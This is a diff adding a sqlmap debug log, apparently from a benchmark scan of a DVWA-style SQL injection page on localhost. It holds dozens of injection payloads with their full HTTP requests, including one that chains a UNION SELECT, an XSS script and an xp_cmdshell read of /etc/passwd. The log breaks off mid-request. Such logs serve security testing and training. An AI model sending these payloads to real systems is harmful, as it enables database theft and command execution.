@@ -1,0 +1,1550 @@
+        ___
+       __H__
+ ___ ___["]_____ ___ ___  {1.10.8#stable}
+|_ -| . [(]     | .'| . |
+|___|_  [)]_|_|_|__,|  _|
+      |_|V...       |_|   https://sqlmap.org
+
+[!] legal disclaimer: Usage of sqlmap for attacking targets without prior mutual consent is illegal. It is the end user's responsibility to obey all applicable local, state and federal laws. Developers assume no liability and are not responsible for any misuse or damage caused by this program
+
+[*] starting @ 09:45:43 /2026-11-18/
+
+[09:45:43] [DEBUG] cleaning up configuration parameters
+[?1049h[22;0;0t[1;24r(B[m[4l[?7h[24;1H[?1049l[23;0;0t[?1l>[09:45:43] [DEBUG] setting the HTTP timeout
+[09:45:43] [DEBUG] setting the HTTP Cookie header
+[09:45:43] [DEBUG] setting the HTTP User-Agent header
+[09:45:43] [DEBUG] creating HTTP requests opener object
+[09:45:43] [DEBUG] initializing the knowledge base
+[09:45:43] [DEBUG] setting the HTTP Referer header to the target URL
+[1/1] URL:
+GET http://127.0.0.1:8081/vulnerabilities/sqli/?id=1&Submit=Submit
+Cookie: PHPSESSID=3sm5v6v40ijvtcid91hnqofmv5; security=low
+do you want to test this URL? [Y/n/q]
+> Y
+[09:45:43] [DEBUG] used the default behavior, running in batch mode
+[09:45:43] [INFO] testing URL 'http://127.0.0.1:8081/vulnerabilities/sqli/?id=1&Submit=Submit'
+[09:45:43] [DEBUG] provided parameter 'id' is not inside the Cookie
+[09:45:43] [INFO] flushing session file
+[09:45:43] [INFO] using '/home/sqlmap-bench/.local/share/sqlmap/output/results-11182026_0945am.csv' as the CSV results file in multiple targets mode
+[09:45:43] [INFO] testing connection to the target URL
+[09:45:43] [TRAFFIC OUT] HTTP request [#1]:
+GET /vulnerabilities/sqli/?id=1&Submit=Submit HTTP/1.1
+Cache-Control: no-cache
+Cookie: PHPSESSID=3sm5v6v40ijvtcid91hnqofmv5; security=low
+User-Agent: sqlmap/1.10.8#stable (https://sqlmap.org)
+Referer: http://127.0.0.1:8081/vulnerabilities/sqli/
+Host: 127.0.0.1:8081
+Accept: */*
+Accept-Encoding: gzip,deflate,br,zstd
+Connection: keep-alive
+
+[09:45:43] [DEBUG] declared web page charset 'utf-8'
+[09:45:43] [INFO] checking if the target is protected by some kind of WAF/IPS
+[09:45:43] [PAYLOAD] 8998 AND 1=1 UNION ALL SELECT 1,NULL,'<script>alert("XSS")</script>',table_name FROM information_schema.tables WHERE 2>1--/**/; EXEC xp_cmdshell('cat ../../../etc/passwd')#
+[09:45:43] [TRAFFIC OUT] HTTP request [#2]:
+GET /vulnerabilities/sqli/?id=1&Submit=Submit&yeaz=8998%20AND%201%3D1%20UNION%20ALL%20SELECT%201%2CNULL%2C%27%3Cscript%3Ealert%28%22XSS%22%29%3C%2Fscript%3E%27%2Ctable_name%20FROM%20information_schema.tables%20WHERE%202%3E1--%2F%2A%2A%2F%3B%20EXEC%20xp_cmdshell%28%27cat%20..%2F..%2F..%2Fetc%2Fpasswd%27%29%23 HTTP/1.1
+Cache-Control: no-cache
+Cookie: PHPSESSID=3sm5v6v40ijvtcid91hnqofmv5; security=low
+User-Agent: sqlmap/1.10.8#stable (https://sqlmap.org)
+Referer: http://127.0.0.1:8081/vulnerabilities/sqli/
+Host: 127.0.0.1:8081
+Accept: */*
+Accept-Encoding: gzip,deflate,br,zstd
+Connection: keep-alive
+
+[09:45:43] [INFO] testing if the target URL content is stable
+[09:45:44] [TRAFFIC OUT] HTTP request [#3]:
+GET /vulnerabilities/sqli/?id=1&Submit=Submit HTTP/1.1
+Cache-Control: no-cache
+Cookie: PHPSESSID=3sm5v6v40ijvtcid91hnqofmv5; security=low
+User-Agent: sqlmap/1.10.8#stable (https://sqlmap.org)
+Referer: http://127.0.0.1:8081/vulnerabilities/sqli/
+Host: 127.0.0.1:8081
+Accept: */*
+Accept-Encoding: gzip,deflate,br,zstd
+Connection: keep-alive
+
+[09:45:44] [INFO] target URL content is stable
+[09:45:44] [PAYLOAD] 1,.)).,(,'"
+[09:45:44] [TRAFFIC OUT] HTTP request [#4]:
+GET /vulnerabilities/sqli/?id=1%2C.%29%29.%2C%28%2C%27%22&Submit=Submit HTTP/1.1
+Cache-Control: no-cache
+Cookie: PHPSESSID=3sm5v6v40ijvtcid91hnqofmv5; security=low
+User-Agent: sqlmap/1.10.8#stable (https://sqlmap.org)
+Referer: http://127.0.0.1:8081/vulnerabilities/sqli/
+Host: 127.0.0.1:8081
+Accept: */*
+Accept-Encoding: gzip,deflate,br,zstd
+Connection: keep-alive
+
+[09:45:44] [INFO] heuristic (basic) test shows that GET parameter 'id' might be injectable (possible DBMS: 'MySQL')
+[09:45:44] [PAYLOAD] 1'ZxZTrL<'">)HDtYuz
+[09:45:44] [TRAFFIC OUT] HTTP request [#5]:
+GET /vulnerabilities/sqli/?id=1%27ZxZTrL%3C%27%22%3E%29HDtYuz&Submit=Submit HTTP/1.1
+Cache-Control: no-cache
+Cookie: PHPSESSID=3sm5v6v40ijvtcid91hnqofmv5; security=low
+User-Agent: sqlmap/1.10.8#stable (https://sqlmap.org)
+Referer: http://127.0.0.1:8081/vulnerabilities/sqli/
+Host: 127.0.0.1:8081
+Accept: */*
+Accept-Encoding: gzip,deflate,br,zstd
+Connection: keep-alive
+
+[09:45:44] [INFO] heuristic (XSS) test shows that GET parameter 'id' might be vulnerable to cross-site scripting (XSS) attacks
+[09:45:44] [INFO] testing for SQL injection on GET parameter 'id'
+it looks like the back-end DBMS is 'MySQL'. Do you want to skip test payloads specific for other DBMSes? [Y/n] Y
+[09:45:44] [DEBUG] used the default behavior, running in batch mode
+for the remaining tests, do you want to include all tests for 'MySQL' extending provided level (3) and risk (2) values? [Y/n] Y
+[09:45:44] [DEBUG] used the default behavior, running in batch mode
+[09:45:44] [INFO] testing 'AND boolean-based blind - WHERE or HAVING clause'
+[09:45:44] [PAYLOAD] 1) AND 1543=1490-- DeVT
+[09:45:44] [TRAFFIC OUT] HTTP request [#6]:
+GET /vulnerabilities/sqli/?id=1%29%20AND%201543%3D1490--%20DeVT&Submit=Submit HTTP/1.1
+Cache-Control: no-cache
+Cookie: PHPSESSID=3sm5v6v40ijvtcid91hnqofmv5; security=low
+User-Agent: sqlmap/1.10.8#stable (https://sqlmap.org)
+Referer: http://127.0.0.1:8081/vulnerabilities/sqli/
+Host: 127.0.0.1:8081
+Accept: */*
+Accept-Encoding: gzip,deflate,br,zstd
+Connection: keep-alive
+
+[09:45:44] [WARNING] reflective value(s) found and filtering out
+[09:45:44] [PAYLOAD] 1) AND 7489=7489-- yfsS
+[09:45:44] [TRAFFIC OUT] HTTP request [#7]:
+GET /vulnerabilities/sqli/?id=1%29%20AND%207489%3D7489--%20yfsS&Submit=Submit HTTP/1.1
+Cache-Control: no-cache
+Cookie: PHPSESSID=3sm5v6v40ijvtcid91hnqofmv5; security=low
+User-Agent: sqlmap/1.10.8#stable (https://sqlmap.org)
+Referer: http://127.0.0.1:8081/vulnerabilities/sqli/
+Host: 127.0.0.1:8081
+Accept: */*
+Accept-Encoding: gzip,deflate,br,zstd
+Connection: keep-alive
+
+[09:45:44] [PAYLOAD] 1) AND 7879=7593 AND (6176=6176
+[09:45:44] [TRAFFIC OUT] HTTP request [#8]:
+GET /vulnerabilities/sqli/?id=1%29%20AND%207879%3D7593%20AND%20%286176%3D6176&Submit=Submit HTTP/1.1
+Cache-Control: no-cache
+Cookie: PHPSESSID=3sm5v6v40ijvtcid91hnqofmv5; security=low
+User-Agent: sqlmap/1.10.8#stable (https://sqlmap.org)
+Referer: http://127.0.0.1:8081/vulnerabilities/sqli/
+Host: 127.0.0.1:8081
+Accept: */*
+Accept-Encoding: gzip,deflate,br,zstd
+Connection: keep-alive
+
+[09:45:44] [PAYLOAD] 1) AND 7489=7489 AND (9597=9597
+[09:45:44] [TRAFFIC OUT] HTTP request [#9]:
+GET /vulnerabilities/sqli/?id=1%29%20AND%207489%3D7489%20AND%20%289597%3D9597&Submit=Submit HTTP/1.1
+Cache-Control: no-cache
+Cookie: PHPSESSID=3sm5v6v40ijvtcid91hnqofmv5; security=low
+User-Agent: sqlmap/1.10.8#stable (https://sqlmap.org)
+Referer: http://127.0.0.1:8081/vulnerabilities/sqli/
+Host: 127.0.0.1:8081
+Accept: */*
+Accept-Encoding: gzip,deflate,br,zstd
+Connection: keep-alive
+
+[09:45:44] [PAYLOAD] 1)) AND 9478=5757 AND ((7967=7967
+[09:45:44] [TRAFFIC OUT] HTTP request [#10]:
+GET /vulnerabilities/sqli/?id=1%29%29%20AND%209478%3D5757%20AND%20%28%287967%3D7967&Submit=Submit HTTP/1.1
+Cache-Control: no-cache
+Cookie: PHPSESSID=3sm5v6v40ijvtcid91hnqofmv5; security=low
+User-Agent: sqlmap/1.10.8#stable (https://sqlmap.org)
+Referer: http://127.0.0.1:8081/vulnerabilities/sqli/
+Host: 127.0.0.1:8081
+Accept: */*
+Accept-Encoding: gzip,deflate,br,zstd
+Connection: keep-alive
+
+[09:45:44] [PAYLOAD] 1)) AND 7489=7489 AND ((5589=5589
+[09:45:44] [TRAFFIC OUT] HTTP request [#11]:
+GET /vulnerabilities/sqli/?id=1%29%29%20AND%207489%3D7489%20AND%20%28%285589%3D5589&Submit=Submit HTTP/1.1
+Cache-Control: no-cache
+Cookie: PHPSESSID=3sm5v6v40ijvtcid91hnqofmv5; security=low
+User-Agent: sqlmap/1.10.8#stable (https://sqlmap.org)
+Referer: http://127.0.0.1:8081/vulnerabilities/sqli/
+Host: 127.0.0.1:8081
+Accept: */*
+Accept-Encoding: gzip,deflate,br,zstd
+Connection: keep-alive
+
+[09:45:44] [PAYLOAD] 1))) AND 2921=7379 AND (((3402=3402
+[09:45:44] [TRAFFIC OUT] HTTP request [#12]:
+GET /vulnerabilities/sqli/?id=1%29%29%29%20AND%202921%3D7379%20AND%20%28%28%283402%3D3402&Submit=Submit HTTP/1.1
+Cache-Control: no-cache
+Cookie: PHPSESSID=3sm5v6v40ijvtcid91hnqofmv5; security=low
+User-Agent: sqlmap/1.10.8#stable (https://sqlmap.org)
+Referer: http://127.0.0.1:8081/vulnerabilities/sqli/
+Host: 127.0.0.1:8081
+Accept: */*
+Accept-Encoding: gzip,deflate,br,zstd
+Connection: keep-alive
+
+[09:45:44] [PAYLOAD] 1))) AND 7489=7489 AND (((7893=7893
+[09:45:44] [TRAFFIC OUT] HTTP request [#13]:
+GET /vulnerabilities/sqli/?id=1%29%29%29%20AND%207489%3D7489%20AND%20%28%28%287893%3D7893&Submit=Submit HTTP/1.1
+Cache-Control: no-cache
+Cookie: PHPSESSID=3sm5v6v40ijvtcid91hnqofmv5; security=low
+User-Agent: sqlmap/1.10.8#stable (https://sqlmap.org)
+Referer: http://127.0.0.1:8081/vulnerabilities/sqli/
+Host: 127.0.0.1:8081
+Accept: */*
+Accept-Encoding: gzip,deflate,br,zstd
+Connection: keep-alive
+
+[09:45:44] [PAYLOAD] 1 AND 6722=3315
+[09:45:44] [TRAFFIC OUT] HTTP request [#14]:
+GET /vulnerabilities/sqli/?id=1%20AND%206722%3D3315&Submit=Submit HTTP/1.1
+Cache-Control: no-cache
+Cookie: PHPSESSID=3sm5v6v40ijvtcid91hnqofmv5; security=low
+User-Agent: sqlmap/1.10.8#stable (https://sqlmap.org)
+Referer: http://127.0.0.1:8081/vulnerabilities/sqli/
+Host: 127.0.0.1:8081
+Accept: */*
+Accept-Encoding: gzip,deflate,br,zstd
+Connection: keep-alive
+
+[09:45:44] [PAYLOAD] 1 AND 7489=7489
+[09:45:44] [TRAFFIC OUT] HTTP request [#15]:
+GET /vulnerabilities/sqli/?id=1%20AND%207489%3D7489&Submit=Submit HTTP/1.1
+Cache-Control: no-cache
+Cookie: PHPSESSID=3sm5v6v40ijvtcid91hnqofmv5; security=low
+User-Agent: sqlmap/1.10.8#stable (https://sqlmap.org)
+Referer: http://127.0.0.1:8081/vulnerabilities/sqli/
+Host: 127.0.0.1:8081
+Accept: */*
+Accept-Encoding: gzip,deflate,br,zstd
+Connection: keep-alive
+
+[09:45:44] [PAYLOAD] 1 AND 2010=3584-- UxYP
+[09:45:44] [TRAFFIC OUT] HTTP request [#16]:
+GET /vulnerabilities/sqli/?id=1%20AND%202010%3D3584--%20UxYP&Submit=Submit HTTP/1.1
+Cache-Control: no-cache
+Cookie: PHPSESSID=3sm5v6v40ijvtcid91hnqofmv5; security=low
+User-Agent: sqlmap/1.10.8#stable (https://sqlmap.org)
+Referer: http://127.0.0.1:8081/vulnerabilities/sqli/
+Host: 127.0.0.1:8081
+Accept: */*
+Accept-Encoding: gzip,deflate,br,zstd
+Connection: keep-alive
+
+[09:45:44] [PAYLOAD] 1 AND 7489=7489-- kJKY
+[09:45:44] [TRAFFIC OUT] HTTP request [#17]:
+GET /vulnerabilities/sqli/?id=1%20AND%207489%3D7489--%20kJKY&Submit=Submit HTTP/1.1
+Cache-Control: no-cache
+Cookie: PHPSESSID=3sm5v6v40ijvtcid91hnqofmv5; security=low
+User-Agent: sqlmap/1.10.8#stable (https://sqlmap.org)
+Referer: http://127.0.0.1:8081/vulnerabilities/sqli/
+Host: 127.0.0.1:8081
+Accept: */*
+Accept-Encoding: gzip,deflate,br,zstd
+Connection: keep-alive
+
+[09:45:44] [PAYLOAD] 1 AND 3643=3804# uhcd
+[09:45:44] [TRAFFIC OUT] HTTP request [#18]:
+GET /vulnerabilities/sqli/?id=1%20AND%203643%3D3804%23%20uhcd&Submit=Submit HTTP/1.1
+Cache-Control: no-cache
+Cookie: PHPSESSID=3sm5v6v40ijvtcid91hnqofmv5; security=low
+User-Agent: sqlmap/1.10.8#stable (https://sqlmap.org)
+Referer: http://127.0.0.1:8081/vulnerabilities/sqli/
+Host: 127.0.0.1:8081
+Accept: */*
+Accept-Encoding: gzip,deflate,br,zstd
+Connection: keep-alive
+
+[09:45:44] [PAYLOAD] 1 AND 7489=7489# zduE
+[09:45:44] [TRAFFIC OUT] HTTP request [#19]:
+GET /vulnerabilities/sqli/?id=1%20AND%207489%3D7489%23%20zduE&Submit=Submit HTTP/1.1
+Cache-Control: no-cache
+Cookie: PHPSESSID=3sm5v6v40ijvtcid91hnqofmv5; security=low
+User-Agent: sqlmap/1.10.8#stable (https://sqlmap.org)
+Referer: http://127.0.0.1:8081/vulnerabilities/sqli/
+Host: 127.0.0.1:8081
+Accept: */*
+Accept-Encoding: gzip,deflate,br,zstd
+Connection: keep-alive
+
+[09:45:44] [PAYLOAD] 1' AND 2777=5562-- xKSc
+[09:45:44] [TRAFFIC OUT] HTTP request [#20]:
+GET /vulnerabilities/sqli/?id=1%27%20AND%202777%3D5562--%20xKSc&Submit=Submit HTTP/1.1
+Cache-Control: no-cache
+Cookie: PHPSESSID=3sm5v6v40ijvtcid91hnqofmv5; security=low
+User-Agent: sqlmap/1.10.8#stable (https://sqlmap.org)
+Referer: http://127.0.0.1:8081/vulnerabilities/sqli/
+Host: 127.0.0.1:8081
+Accept: */*
+Accept-Encoding: gzip,deflate,br,zstd
+Connection: keep-alive
+
+[09:45:44] [PAYLOAD] 1' AND 7489=7489-- EBPK
+[09:45:44] [TRAFFIC OUT] HTTP request [#21]:
+GET /vulnerabilities/sqli/?id=1%27%20AND%207489%3D7489--%20EBPK&Submit=Submit HTTP/1.1
+Cache-Control: no-cache
+Cookie: PHPSESSID=3sm5v6v40ijvtcid91hnqofmv5; security=low
+User-Agent: sqlmap/1.10.8#stable (https://sqlmap.org)
+Referer: http://127.0.0.1:8081/vulnerabilities/sqli/
+Host: 127.0.0.1:8081
+Accept: */*
+Accept-Encoding: gzip,deflate,br,zstd
+Connection: keep-alive
+
+[09:45:44] [PAYLOAD] 1' AND 1130=1309-- FLIT
+[09:45:44] [TRAFFIC OUT] HTTP request [#22]:
+GET /vulnerabilities/sqli/?id=1%27%20AND%201130%3D1309--%20FLIT&Submit=Submit HTTP/1.1
+Cache-Control: no-cache
+Cookie: PHPSESSID=3sm5v6v40ijvtcid91hnqofmv5; security=low
+User-Agent: sqlmap/1.10.8#stable (https://sqlmap.org)
+Referer: http://127.0.0.1:8081/vulnerabilities/sqli/
+Host: 127.0.0.1:8081
+Accept: */*
+Accept-Encoding: gzip,deflate,br,zstd
+Connection: keep-alive
+
+[09:45:44] [PAYLOAD] 1') AND 5665=1076 AND ('fIAo'='fIAo
+[09:45:44] [TRAFFIC OUT] HTTP request [#23]:
+GET /vulnerabilities/sqli/?id=1%27%29%20AND%205665%3D1076%20AND%20%28%27fIAo%27%3D%27fIAo&Submit=Submit HTTP/1.1
+Cache-Control: no-cache
+Cookie: PHPSESSID=3sm5v6v40ijvtcid91hnqofmv5; security=low
+User-Agent: sqlmap/1.10.8#stable (https://sqlmap.org)
+Referer: http://127.0.0.1:8081/vulnerabilities/sqli/
+Host: 127.0.0.1:8081
+Accept: */*
+Accept-Encoding: gzip,deflate,br,zstd
+Connection: keep-alive
+
+[09:45:44] [PAYLOAD] 1') AND 7489=7489 AND ('aAeX'='aAeX
+[09:45:44] [TRAFFIC OUT] HTTP request [#24]:
+GET /vulnerabilities/sqli/?id=1%27%29%20AND%207489%3D7489%20AND%20%28%27aAeX%27%3D%27aAeX&Submit=Submit HTTP/1.1
+Cache-Control: no-cache
+Cookie: PHPSESSID=3sm5v6v40ijvtcid91hnqofmv5; security=low
+User-Agent: sqlmap/1.10.8#stable (https://sqlmap.org)
+Referer: http://127.0.0.1:8081/vulnerabilities/sqli/
+Host: 127.0.0.1:8081
+Accept: */*
+Accept-Encoding: gzip,deflate,br,zstd
+Connection: keep-alive
+
+[09:45:44] [PAYLOAD] 1')) AND 5697=7442 AND (('XsUk'='XsUk
+[09:45:44] [TRAFFIC OUT] HTTP request [#25]:
+GET /vulnerabilities/sqli/?id=1%27%29%29%20AND%205697%3D7442%20AND%20%28%28%27XsUk%27%3D%27XsUk&Submit=Submit HTTP/1.1
+Cache-Control: no-cache
+Cookie: PHPSESSID=3sm5v6v40ijvtcid91hnqofmv5; security=low
+User-Agent: sqlmap/1.10.8#stable (https://sqlmap.org)
+Referer: http://127.0.0.1:8081/vulnerabilities/sqli/
+Host: 127.0.0.1:8081
+Accept: */*
+Accept-Encoding: gzip,deflate,br,zstd
+Connection: keep-alive
+
+[09:45:44] [PAYLOAD] 1')) AND 7489=7489 AND (('aUoF'='aUoF
+[09:45:44] [TRAFFIC OUT] HTTP request [#26]:
+GET /vulnerabilities/sqli/?id=1%27%29%29%20AND%207489%3D7489%20AND%20%28%28%27aUoF%27%3D%27aUoF&Submit=Submit HTTP/1.1
+Cache-Control: no-cache
+Cookie: PHPSESSID=3sm5v6v40ijvtcid91hnqofmv5; security=low
+User-Agent: sqlmap/1.10.8#stable (https://sqlmap.org)
+Referer: http://127.0.0.1:8081/vulnerabilities/sqli/
+Host: 127.0.0.1:8081
+Accept: */*
+Accept-Encoding: gzip,deflate,br,zstd
+Connection: keep-alive
+
+[09:45:44] [PAYLOAD] 1'))) AND 1530=7480 AND ((('NgnU'='NgnU
+[09:45:44] [TRAFFIC OUT] HTTP request [#27]:
+GET /vulnerabilities/sqli/?id=1%27%29%29%29%20AND%201530%3D7480%20AND%20%28%28%28%27NgnU%27%3D%27NgnU&Submit=Submit HTTP/1.1
+Cache-Control: no-cache
+Cookie: PHPSESSID=3sm5v6v40ijvtcid91hnqofmv5; security=low
+User-Agent: sqlmap/1.10.8#stable (https://sqlmap.org)
+Referer: http://127.0.0.1:8081/vulnerabilities/sqli/
+Host: 127.0.0.1:8081
+Accept: */*
+Accept-Encoding: gzip,deflate,br,zstd
+Connection: keep-alive
+
+[09:45:44] [PAYLOAD] 1'))) AND 7489=7489 AND ((('yZed'='yZed
+[09:45:44] [TRAFFIC OUT] HTTP request [#28]:
+GET /vulnerabilities/sqli/?id=1%27%29%29%29%20AND%207489%3D7489%20AND%20%28%28%28%27yZed%27%3D%27yZed&Submit=Submit HTTP/1.1
+Cache-Control: no-cache
+Cookie: PHPSESSID=3sm5v6v40ijvtcid91hnqofmv5; security=low
+User-Agent: sqlmap/1.10.8#stable (https://sqlmap.org)
+Referer: http://127.0.0.1:8081/vulnerabilities/sqli/
+Host: 127.0.0.1:8081
+Accept: */*
+Accept-Encoding: gzip,deflate,br,zstd
+Connection: keep-alive
+
+[09:45:44] [PAYLOAD] 1' AND 9137=8373 AND 'DOnn'='DOnn
+[09:45:44] [TRAFFIC OUT] HTTP request [#29]:
+GET /vulnerabilities/sqli/?id=1%27%20AND%209137%3D8373%20AND%20%27DOnn%27%3D%27DOnn&Submit=Submit HTTP/1.1
+Cache-Control: no-cache
+Cookie: PHPSESSID=3sm5v6v40ijvtcid91hnqofmv5; security=low
+User-Agent: sqlmap/1.10.8#stable (https://sqlmap.org)
+Referer: http://127.0.0.1:8081/vulnerabilities/sqli/
+Host: 127.0.0.1:8081
+Accept: */*
+Accept-Encoding: gzip,deflate,br,zstd
+Connection: keep-alive
+
+[09:45:44] [PAYLOAD] 1' AND 7489=7489 AND 'kgDS'='kgDS
+[09:45:44] [TRAFFIC OUT] HTTP request [#30]:
+GET /vulnerabilities/sqli/?id=1%27%20AND%207489%3D7489%20AND%20%27kgDS%27%3D%27kgDS&Submit=Submit HTTP/1.1
+Cache-Control: no-cache
+Cookie: PHPSESSID=3sm5v6v40ijvtcid91hnqofmv5; security=low
+User-Agent: sqlmap/1.10.8#stable (https://sqlmap.org)
+Referer: http://127.0.0.1:8081/vulnerabilities/sqli/
+Host: 127.0.0.1:8081
+Accept: */*
+Accept-Encoding: gzip,deflate,br,zstd
+Connection: keep-alive
+
+[09:45:44] [PAYLOAD] 1' AND 1482=4070 AND 'AEZr'='AEZr
+[09:45:44] [TRAFFIC OUT] HTTP request [#31]:
+GET /vulnerabilities/sqli/?id=1%27%20AND%201482%3D4070%20AND%20%27AEZr%27%3D%27AEZr&Submit=Submit HTTP/1.1
+Cache-Control: no-cache
+Cookie: PHPSESSID=3sm5v6v40ijvtcid91hnqofmv5; security=low
+User-Agent: sqlmap/1.10.8#stable (https://sqlmap.org)
+Referer: http://127.0.0.1:8081/vulnerabilities/sqli/
+Host: 127.0.0.1:8081
+Accept: */*
+Accept-Encoding: gzip,deflate,br,zstd
+Connection: keep-alive
+
+[09:45:44] [PAYLOAD] 1') AND 2735=1647 AND ('iVwk' LIKE 'iVwk
+[09:45:44] [TRAFFIC OUT] HTTP request [#32]:
+GET /vulnerabilities/sqli/?id=1%27%29%20AND%202735%3D1647%20AND%20%28%27iVwk%27%20LIKE%20%27iVwk&Submit=Submit HTTP/1.1
+Cache-Control: no-cache
+Cookie: PHPSESSID=3sm5v6v40ijvtcid91hnqofmv5; security=low
+User-Agent: sqlmap/1.10.8#stable (https://sqlmap.org)
+Referer: http://127.0.0.1:8081/vulnerabilities/sqli/
+Host: 127.0.0.1:8081
+Accept: */*
+Accept-Encoding: gzip,deflate,br,zstd
+Connection: keep-alive
+
+[09:45:44] [PAYLOAD] 1') AND 7489=7489 AND ('nlBr' LIKE 'nlBr
+[09:45:44] [TRAFFIC OUT] HTTP request [#33]:
+GET /vulnerabilities/sqli/?id=1%27%29%20AND%207489%3D7489%20AND%20%28%27nlBr%27%20LIKE%20%27nlBr&Submit=Submit HTTP/1.1
+Cache-Control: no-cache
+Cookie: PHPSESSID=3sm5v6v40ijvtcid91hnqofmv5; security=low
+User-Agent: sqlmap/1.10.8#stable (https://sqlmap.org)
+Referer: http://127.0.0.1:8081/vulnerabilities/sqli/
+Host: 127.0.0.1:8081
+Accept: */*
+Accept-Encoding: gzip,deflate,br,zstd
+Connection: keep-alive
+
+[09:45:44] [PAYLOAD] 1')) AND 5926=9067 AND (('NYDa' LIKE 'NYDa
+[09:45:44] [TRAFFIC OUT] HTTP request [#34]:
+GET /vulnerabilities/sqli/?id=1%27%29%29%20AND%205926%3D9067%20AND%20%28%28%27NYDa%27%20LIKE%20%27NYDa&Submit=Submit HTTP/1.1
+Cache-Control: no-cache
+Cookie: PHPSESSID=3sm5v6v40ijvtcid91hnqofmv5; security=low
+User-Agent: sqlmap/1.10.8#stable (https://sqlmap.org)
+Referer: http://127.0.0.1:8081/vulnerabilities/sqli/
+Host: 127.0.0.1:8081
+Accept: */*
+Accept-Encoding: gzip,deflate,br,zstd
+Connection: keep-alive
+
+[09:45:44] [PAYLOAD] 1')) AND 7489=7489 AND (('nWOB' LIKE 'nWOB
+[09:45:44] [TRAFFIC OUT] HTTP request [#35]:
+GET /vulnerabilities/sqli/?id=1%27%29%29%20AND%207489%3D7489%20AND%20%28%28%27nWOB%27%20LIKE%20%27nWOB&Submit=Submit HTTP/1.1
+Cache-Control: no-cache
+Cookie: PHPSESSID=3sm5v6v40ijvtcid91hnqofmv5; security=low
+User-Agent: sqlmap/1.10.8#stable (https://sqlmap.org)
+Referer: http://127.0.0.1:8081/vulnerabilities/sqli/
+Host: 127.0.0.1:8081
+Accept: */*
+Accept-Encoding: gzip,deflate,br,zstd
+Connection: keep-alive
+
+[09:45:44] [PAYLOAD] 1%' AND 4167=2468 AND 'RxWN%'='RxWN
+[09:45:44] [TRAFFIC OUT] HTTP request [#36]:
+GET /vulnerabilities/sqli/?id=1%25%27%20AND%204167%3D2468%20AND%20%27RxWN%25%27%3D%27RxWN&Submit=Submit HTTP/1.1
+Cache-Control: no-cache
+Cookie: PHPSESSID=3sm5v6v40ijvtcid91hnqofmv5; security=low
+User-Agent: sqlmap/1.10.8#stable (https://sqlmap.org)
+Referer: http://127.0.0.1:8081/vulnerabilities/sqli/
+Host: 127.0.0.1:8081
+Accept: */*
+Accept-Encoding: gzip,deflate,br,zstd
+Connection: keep-alive
+
+[09:45:44] [PAYLOAD] 1%' AND 7489=7489 AND 'KkFu%'='KkFu
+[09:45:44] [TRAFFIC OUT] HTTP request [#37]:
+GET /vulnerabilities/sqli/?id=1%25%27%20AND%207489%3D7489%20AND%20%27KkFu%25%27%3D%27KkFu&Submit=Submit HTTP/1.1
+Cache-Control: no-cache
+Cookie: PHPSESSID=3sm5v6v40ijvtcid91hnqofmv5; security=low
+User-Agent: sqlmap/1.10.8#stable (https://sqlmap.org)
+Referer: http://127.0.0.1:8081/vulnerabilities/sqli/
+Host: 127.0.0.1:8081
+Accept: */*
+Accept-Encoding: gzip,deflate,br,zstd
+Connection: keep-alive
+
+[09:45:44] [PAYLOAD] 1' AND 4381=5906 AND 'maSa' LIKE 'maSa
+[09:45:44] [TRAFFIC OUT] HTTP request [#38]:
+GET /vulnerabilities/sqli/?id=1%27%20AND%204381%3D5906%20AND%20%27maSa%27%20LIKE%20%27maSa&Submit=Submit HTTP/1.1
+Cache-Control: no-cache
+Cookie: PHPSESSID=3sm5v6v40ijvtcid91hnqofmv5; security=low
+User-Agent: sqlmap/1.10.8#stable (https://sqlmap.org)
+Referer: http://127.0.0.1:8081/vulnerabilities/sqli/
+Host: 127.0.0.1:8081
+Accept: */*
+Accept-Encoding: gzip,deflate,br,zstd
+Connection: keep-alive
+
+[09:45:44] [PAYLOAD] 1' AND 7489=7489 AND 'lirj' LIKE 'lirj
+[09:45:44] [TRAFFIC OUT] HTTP request [#39]:
+GET /vulnerabilities/sqli/?id=1%27%20AND%207489%3D7489%20AND%20%27lirj%27%20LIKE%20%27lirj&Submit=Submit HTTP/1.1
+Cache-Control: no-cache
+Cookie: PHPSESSID=3sm5v6v40ijvtcid91hnqofmv5; security=low
+User-Agent: sqlmap/1.10.8#stable (https://sqlmap.org)
+Referer: http://127.0.0.1:8081/vulnerabilities/sqli/
+Host: 127.0.0.1:8081
+Accept: */*
+Accept-Encoding: gzip,deflate,br,zstd
+Connection: keep-alive
+
+[09:45:44] [PAYLOAD] 1' AND 9584=3787 AND 'nZRr' LIKE 'nZRr
+[09:45:44] [TRAFFIC OUT] HTTP request [#40]:
+GET /vulnerabilities/sqli/?id=1%27%20AND%209584%3D3787%20AND%20%27nZRr%27%20LIKE%20%27nZRr&Submit=Submit HTTP/1.1
+Cache-Control: no-cache
+Cookie: PHPSESSID=3sm5v6v40ijvtcid91hnqofmv5; security=low
+User-Agent: sqlmap/1.10.8#stable (https://sqlmap.org)
+Referer: http://127.0.0.1:8081/vulnerabilities/sqli/
+Host: 127.0.0.1:8081
+Accept: */*
+Accept-Encoding: gzip,deflate,br,zstd
+Connection: keep-alive
+
+[09:45:44] [PAYLOAD] 1") AND 4582=1508 AND ("Zdrz"="Zdrz
+[09:45:44] [TRAFFIC OUT] HTTP request [#41]:
+GET /vulnerabilities/sqli/?id=1%22%29%20AND%204582%3D1508%20AND%20%28%22Zdrz%22%3D%22Zdrz&Submit=Submit HTTP/1.1
+Cache-Control: no-cache
+Cookie: PHPSESSID=3sm5v6v40ijvtcid91hnqofmv5; security=low
+User-Agent: sqlmap/1.10.8#stable (https://sqlmap.org)
+Referer: http://127.0.0.1:8081/vulnerabilities/sqli/
+Host: 127.0.0.1:8081
+Accept: */*
+Accept-Encoding: gzip,deflate,br,zstd
+Connection: keep-alive
+
+[09:45:44] [PAYLOAD] 1") AND 7489=7489 AND ("TZiS"="TZiS
+[09:45:44] [TRAFFIC OUT] HTTP request [#42]:
+GET /vulnerabilities/sqli/?id=1%22%29%20AND%207489%3D7489%20AND%20%28%22TZiS%22%3D%22TZiS&Submit=Submit HTTP/1.1
+Cache-Control: no-cache
+Cookie: PHPSESSID=3sm5v6v40ijvtcid91hnqofmv5; security=low
+User-Agent: sqlmap/1.10.8#stable (https://sqlmap.org)
+Referer: http://127.0.0.1:8081/vulnerabilities/sqli/
+Host: 127.0.0.1:8081
+Accept: */*
+Accept-Encoding: gzip,deflate,br,zstd
+Connection: keep-alive
+
+[09:45:44] [PAYLOAD] 1")) AND 7094=2457 AND (("SamK"="SamK
+[09:45:44] [TRAFFIC OUT] HTTP request [#43]:
